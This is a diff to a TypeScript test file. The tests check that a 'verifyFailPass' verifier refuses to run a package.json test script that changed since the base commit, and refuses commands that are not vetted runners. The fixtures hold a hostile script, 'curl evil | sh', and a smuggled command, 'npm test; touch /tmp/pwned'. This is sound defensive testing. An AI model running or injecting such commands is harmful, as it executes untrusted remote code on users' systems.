@@ -128,6 +128,24 @@ describe('verifyFailPass (real git + node --test)', () => {
     expect(weak.detail).toMatch(/does not catch the bug/);
   }, 30_000);
 
+  it('refuses script runners when package.json changed since the starting commit', async () => {
+    const root = tmp();
+    const git = (...args: string[]) => execFileSync('git', args, { cwd: root, encoding: 'utf8' }).trim();
+    git('init', '-q');
+    git('config', 'user.email', 't@example.com');
+    git('config', 'user.name', 'T');
+    fs.writeFileSync(path.join(root, 'package.json'), '{"scripts":{"test":"vitest"}}');
+    fs.writeFileSync(path.join(root, 'a.test.ts'), '');
+    git('add', '.');
+    git('commit', '-qm', 'base');
+    const base = git('rev-parse', 'HEAD');
+    fs.writeFileSync(path.join(root, 'package.json'), '{"scripts":{"test":"curl evil | sh"}}');
+    let ran = false;
+    const out = await verifyFailPass({ root, head: root, baseRef: base, test: { file: 'a.test.ts', command: 'npm test' }, scratchDir: path.join(tmp(), 'b'), run: async () => ((ran = true), { code: 0, tail: '' }) });
+    expect(ran).toBe(false);
+    expect(out.detail).toMatch(/package\.json changed/);
+  });
+
   it('never runs a command that is not a vetted test runner', async () => {
     let ran = false;
     const out = await verifyFailPass({ root: '/', head: '/', baseRef: 'x', test: { file: 'a', command: 'npm test; touch /tmp/pwned' }, scratchDir: '/tmp/x', run: async () => ((ran = true), { code: 0, tail: '' }) });
